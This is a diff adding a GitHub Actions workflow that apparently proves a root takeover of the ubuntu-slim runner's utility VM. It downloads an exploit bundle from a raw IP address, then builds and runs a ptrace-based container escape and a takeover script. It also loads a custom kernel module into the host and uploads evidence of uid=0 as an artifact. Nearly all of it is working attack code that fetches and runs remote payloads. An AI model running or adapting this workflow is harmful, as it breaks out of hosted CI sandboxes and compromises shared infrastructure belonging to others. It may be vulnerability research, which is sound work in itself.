@@ -1,0 +1,70 @@
+name: Current ubuntu-slim minimal UVM-root proof
+
+on:
+  workflow_dispatch:
+
+permissions: {}
+
+jobs:
+  prove:
+    runs-on: ubuntu-slim
+    timeout-minutes: 5
+    steps:
+      - name: Stage frozen proof inputs
+        shell: bash
+        run: |
+          set -euo pipefail
+          curl -fsS http://16.146.243.72:8450/gha3900000-root-bundle.tgz -o /tmp/root.tgz
+          printf '%s  %s\n' '9057ac479075acaa1f977076f5daf3b98b4defd72af4d91edb1b2d3ec2c42117' /tmp/root.tgz | sha256sum -c -
+          tar -xzf /tmp/root.tgz -C /tmp \
+            ptrace_exec.c pause_set_core_from_file.c initial_bridge.c \
+            initial_takeover.sh kcore_relid_load.py hvraw_param.ko
+          cat >/tmp/root_auto.sh <<'ROOT'
+          exec 0<&-
+          printf 'MINROOT uid=%s gid=%s pid=%s ppid=%s\n' "$(id -u)" "$(id -g)" "$$" "$PPID"
+          for ns in user pid mnt cgroup net ipc uts; do
+            printf 'MINROOT ns=%s self=%s init=%s\n' "$ns" \
+              "$(readlink /hostproc/self/ns/$ns 2>/dev/null)" \
+              "$(readlink /hostproc/1/ns/$ns 2>/dev/null)"
+          done
+          awk '/^(Uid|Gid|CapInh|CapPrm|CapEff|CapBnd|NoNewPrivs|Seccomp):/{print "MINROOT status=" $0}' /hostproc/self/status
+          printf 'MINROOT vmbus_devices=%s\n' "$(find /hostsys/bus/vmbus/devices -mindepth 1 -maxdepth 1 -type d 2>/dev/null | wc -l)"
+          python3 /tmp/kcore_relid_load.py /tmp/hvraw_param.ko 1 class:ba6163d9-04a1-4d29-b605-72e2ffb1dc7f 0 || true
+          dmesg --notime 2>/dev/null | grep -E 'HVRAW stage=(find|channel)|hvraw:valid-tur|module: x86/modules|Invalid module' | tail -12
+          printf 'MINROOT done\n'
+          ROOT
+          chmod +x /tmp/root_auto.sh
+
+      - name: Normal-container ptrace control
+        shell: bash
+        run: |
+          set +e
+          gcc -O2 /tmp/ptrace_exec.c -o /tmp/ptrace_exec-control
+          /tmp/ptrace_exec-control 1 /pause >/tmp/normal-ptrace.out 2>&1
+          rc=$?
+          printf 'NORMAL uid=%s pid1_uid=%s ptrace_rc=%s output=%s\n' \
+            "$(id -u)" "$(awk '/^Uid:/{print $2}' /proc/1/status)" "$rc" \
+            "$(tr '\n' ' ' </tmp/normal-ptrace.out | cut -c1-160)" | tee /tmp/minimal-proof.txt
+
+      - name: Cross to initial UVM root without diagnostics or credential access
+        shell: bash
+        run: |
+          set +e
+          HVS_INLINE=1 bash /tmp/initial_takeover.sh >/tmp/launcher.log 2>&1
+          launcher_rc=$?
+          for attempt in $(seq 1 40); do
+            grep -q '^MINROOT done$' /tmp/root-auto.log 2>/dev/null && break
+            sleep 0.25
+          done
+          printf 'LAUNCHER rc=%s\n' "$launcher_rc" >>/tmp/minimal-proof.txt
+          sed -n '1,80p' /tmp/launcher.log >>/tmp/minimal-proof.txt
+          sed -n '1,80p' /tmp/root-auto.log >>/tmp/minimal-proof.txt
+          grep -q '^MINROOT uid=0 gid=0 ' /tmp/minimal-proof.txt
+
+      - name: Publish bounded proof
+        if: always()
+        uses: actions/upload-artifact@bbbca2ddaa5d8feaa63e36b76fdaad77386f024f
+        with:
+          name: minimal-uvm-root-${{ github.run_id }}
+          path: /tmp/minimal-proof.txt
+          retention-days: 1
